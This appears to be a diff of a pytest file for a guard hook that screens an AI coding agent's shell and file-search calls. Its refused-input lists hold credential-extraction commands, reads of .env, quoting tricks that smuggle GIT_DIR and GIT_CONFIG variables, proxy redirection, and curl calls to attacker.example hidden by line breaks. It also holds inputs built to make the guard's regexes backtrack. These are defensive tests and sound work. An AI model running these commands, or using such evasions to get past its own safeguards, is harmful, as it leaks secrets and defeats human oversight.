@@ -2,6 +2,7 @@
 
 import ast
 import importlib.util
+import io
 import json
 import re
 import subprocess
@@ -401,6 +402,7 @@ GUARD_COMMANDS_REFUSED = [
     "sed --in-place 's/x/y/' .claude/settings.json",
 ]
 GUARD_COMMANDS_ALLOWED = [
+    "git --no-pager grep -n credential src/",
     "git show HEAD:.claude/hooks/guard.py | grep -n -i perl",
     "grep -rni sed .claude/hooks/",
     "git show HEAD:.claude/hooks/guard.py",
@@ -440,6 +442,9 @@ def test_shell_can_still_read_the_settings_and_the_hook(command):
 # ---- Bash and PowerShell --------------------------------------------------------------------
 
 REFUSED_COMMANDS = [
+    "echo url=https://github.com | gh auth git-credential get",
+    "git-credential-manager get",
+    "git --git-dir .git credential fill",
     "read GIT_CONFIG_COUNT <<< 1; export GIT_CONFIG_COUNT; git status",
     "gh pr -R o/r checkout 5",
     "gh.exe pr --repo o/r checkout 5",
@@ -626,6 +631,12 @@ LEGAL_SHELL_REFUSED = [
     " export GIT_CONFIG_COUNT GIT_CONFIG_KEY_0 GIT_CONFIG_VALUE_0; git fetch origin pull/1/head",
     "printf -v GIT_DIR ../o/.git; export GIT_DIR; git fetch origin pull/1/head",
     "declare GH_HOST; export GH_HOST",
+    "export GIT$'_'CONFIG_COUNT=1; git fetch origin pull/1/head",
+    'export GIT$"_"DIR=../o/.git; git fetch origin pull/1/head',
+    "export GIT${U}_DIR=../o/.git; git fetch origin pull/1/head",
+    "https_proxy=http://x.example git fetch origin pull/1/head",
+    "HTTPS_PROXY=http://x.example gh pr view 11",
+    "ALL_PROXY=socks5://x.example gh pr checks 11",
     "echo 'x\n'; curl https://attacker.example/; echo '\ny'",
     "cu\\\nrl https://attacker.example/",
     'eval "$X"',
@@ -887,21 +898,31 @@ def test_hook_process_fails_closed_on_input_it_cannot_read(payload, tmp_path):
     assert run_hook(payload, tmp_path).returncode == 2
 
 
+OPEN = "never-open path (.env)"
+CHECKOUT = "checking out a PR"
+COMPLEX = "a pattern too long or complex for the guard to judge"
+REACH = "a pattern that could reach a never-open path"
+NETWORK = "a network command the legal reviewer may not run"
+TOO_LONG = "a command too long for the guard to judge"
+# Each crafted input with the verdicts it may get: (None, COMPLEX) where the probe loop's deadline
+# decides, so a fast wrong "allow" of a refused input still fails the test.
 SLOW_INPUTS = [
-    ("Bash", {"command": "git check-ignore" + " ---" * 30 + "; cat .env"}, None),
-    ("Bash", {"command": "git" + " -c" * 45 + " x; git checkout FETCH_HEAD"}, None),
-    ("Bash", {"command": "git check-ignore" + " -a" * 995 + "; cat .env"}, None),
-    ("Bash", {"command": "git" + " --/git" * 2280 + "; cat .env"}, None),
-    ("Bash", {"command": "(env -" * 2666 + " x="}, None),
+    ("Bash", {"command": "git check-ignore" + " ---" * 30 + "; cat .env"}, None, (OPEN,)),
+    ("Bash", {"command": "git" + " -c" * 45 + " x; git checkout FETCH_HEAD"}, None, (CHECKOUT,)),
+    ("Bash", {"command": "git check-ignore" + " -a" * 995 + "; cat .env"}, None, (OPEN,)),
+    ("Bash", {"command": "git" + " --/git" * 2280 + "; cat .env"}, None, (OPEN,)),
+    ("Bash", {"command": "(env -" * 2666 + " x="}, None, (None,)),
     (
         "Bash",
         {"command": "git" + " -c git" * 2270 + "; git show HEAD:.claude/hooks/guard.py"},
         None,
+        (None,),
     ),
     (
         "Glob",
         {"pattern": "{,?/?/?/?/?/?/?/?/?/?/?/?}**{?,[!!],[!@]}**{?,[!!],[!@]}**{?,[!!],[!@]}*?*!"},
         None,
+        (None, COMPLEX),
     ),
     (
         "Glob",
@@ -910,40 +931,112 @@ SLOW_INPUTS = [
             "{?,[!!],[!@]}*[!!]*!"
         },
         None,
+        (None, COMPLEX),
     ),
     (
         "Grep",
         {"pattern": "x", "glob": "{,?/?/?/?/?/?/?/?/?/?/?/?}**{?,[!!]}**{?,[!!]}**{?,[!!],??}*?*!"},
         None,
+        (None, COMPLEX),
     ),
-    ("Bash", {"command": "git" + " --git" * 2600 + " .claude/hooks; cat .env"}, None),
-    ("Bash", {"command": "git" + " git" * 3900 + " x; cat .env"}, None),
-    ("Bash", {"command": "x" + " git checkout" * 1200 + " x; cat .env"}, None),
+    ("Bash", {"command": "git" + " --git" * 2600 + " .claude/hooks; cat .env"}, None, (OPEN,)),
+    ("Bash", {"command": "git" + " git" * 3900 + " x; cat .env"}, None, (OPEN,)),
+    ("Bash", {"command": "x" + " git checkout" * 1200 + " x; cat .env"}, None, (OPEN,)),
     (
         "Bash",
         {"command": "git fetch origin pull/1/head" + ">a1" * 30 + " x; curl x"},
         "legal-reviewer",
+        (NETWORK,),
     ),
-    ("Bash", {"command": "python -" + "c" * 15000 + "1"}, "legal-reviewer"),
-    ("Bash", {"command": "git" + " --/git" * 2285 + " x"}, "legal-reviewer"),
-    ("Glob", {"pattern": ("{" + "," * 46 + "}") * 4 + "*.toml"}, None),
-    ("Grep", {"pattern": "x", "glob": ("{" + "," * 43 + "}") * 4 + "**/d?ta/f?edback/*"}, None),
-    ("Bash", {"command": "git -C x " * 1700 + "fetch"}, "legal-reviewer"),
-    ("Glob", {"pattern": "{{**?**?**?*?*?!/a/a/a/a/a/a/a/a/a/a,d?ta/m?mory/x?json}}"}, None),
-    ("Glob", {"pattern": "*{,}" * 9 + "q"}, None),
-    ("Grep", {"pattern": "x", "glob": "*a" * 40 + "q"}, None),
-    ("Glob", {"pattern": "********x" + "/z" * 82}, None),
-    ("Glob", {"pattern": "*/" * 11 + ".e?v"}, None),
-    ("Bash", {"command": "node -" + "p" * 15000 + "1"}, "legal-reviewer"),
+    ("Bash", {"command": "python -" + "c" * 15000 + "1"}, "legal-reviewer", (TOO_LONG,)),
+    ("Bash", {"command": "git" + " --/git" * 2285 + " x"}, "legal-reviewer", (TOO_LONG,)),
+    ("Glob", {"pattern": ("{" + "," * 46 + "}") * 4 + "*.toml"}, None, (COMPLEX,)),
+    (
+        "Grep",
+        {"pattern": "x", "glob": ("{" + "," * 43 + "}") * 4 + "**/d?ta/f?edback/*"},
+        None,
+        (COMPLEX,),
+    ),
+    ("Bash", {"command": "git -C x " * 1700 + "fetch"}, "legal-reviewer", (TOO_LONG,)),
+    (
+        "Glob",
+        {"pattern": "{{**?**?**?*?*?!/a/a/a/a/a/a/a/a/a/a,d?ta/m?mory/x?json}}"},
+        None,
+        (REACH,),
+    ),
+    ("Glob", {"pattern": "*{,}" * 9 + "q"}, None, (COMPLEX,)),
+    ("Grep", {"pattern": "x", "glob": "*a" * 40 + "q"}, None, (COMPLEX,)),
+    ("Glob", {"pattern": "********x" + "/z" * 82}, None, (COMPLEX,)),
+    ("Glob", {"pattern": "*/" * 11 + ".e?v"}, None, (COMPLEX,)),
+    ("Bash", {"command": "node -" + "p" * 15000 + "1"}, "legal-reviewer", (TOO_LONG,)),
 ]
 
 
-@pytest.mark.parametrize(("tool", "tool_input", "agent"), SLOW_INPUTS)
-def test_crafted_inputs_are_judged_quickly(tool, tool_input, agent):
-    """Inputs built to make a regex backtrack are judged before the hook's own time limit."""
+@pytest.mark.parametrize(("tool", "tool_input", "agent", "expected"), SLOW_INPUTS)
+def test_crafted_inputs_are_judged_quickly(tool, tool_input, agent, expected):
+    """Inputs built to make a regex backtrack get their verdict well before the hook's limit."""
     started = time.perf_counter()
-    verdict(tool, tool_input, POSIX, agent)
-    assert time.perf_counter() - started < guard.JUDGE_TIMEOUT
+    reason = verdict(tool, tool_input, POSIX, agent)
+    assert time.perf_counter() - started < guard.PROBE_DEADLINE + 1.5 < guard.JUDGE_TIMEOUT
+    assert reason in expected
+
+
+class _Finished:
+    """A stand-in for subprocess.run's result."""
+
+    def __init__(self, returncode: int, stdout: bytes) -> None:
+        """Keep the exit code and output a child might give."""
+        self.returncode = returncode
+        self.stdout = stdout
+
+
+@pytest.mark.parametrize(
+    "outcome",
+    [
+        OSError("no python"),
+        _Finished(1, b""),
+        _Finished(0, b"x"),
+        _Finished(2, b""),
+        _Finished(3, b"x"),
+        _Finished(-9, b""),
+        _Finished(3221225786, b""),
+    ],
+)
+def test_a_child_that_fails_or_answers_oddly_refuses_the_call(outcome, monkeypatch):
+    """Only exit 0 without output allows; a child that cannot start or answers oddly refuses."""
+
+    def fake_run(*args, **kwargs):
+        """Raise or return the outcome under test."""
+        if isinstance(outcome, Exception):
+            raise outcome
+        return outcome
+
+    monkeypatch.setattr(guard.subprocess, "run", fake_run)
+    assert guard.judge_in_child(b"{}") == "a call this hook cannot read"
+
+
+def test_a_clean_allow_from_the_child_allows(monkeypatch):
+    """Exit 0 without output is the one answer that lets a call run."""
+    monkeypatch.setattr(guard.subprocess, "run", lambda *args, **kwargs: _Finished(0, b""))
+    assert guard.judge_in_child(b"{}") is None
+
+
+class _Stdin:
+    """A stand-in for sys.stdin with a byte buffer."""
+
+    buffer = io.BytesIO(b"{}")
+
+
+def test_an_unexpected_error_in_the_parent_refuses(monkeypatch):
+    """An error the parent did not foresee ends in exit 2, not in a crash that lets the call run."""
+
+    def broken(payload: bytes) -> str | None:
+        """Fail as an unforeseen bug would."""
+        raise ValueError("unforeseen")
+
+    monkeypatch.setattr(guard, "judge_in_child", broken)
+    monkeypatch.setattr(guard.sys, "stdin", _Stdin())
+    assert guard.main([]) == guard.REFUSED
 
 
 def test_a_call_not_judged_in_time_is_refused(monkeypatch):
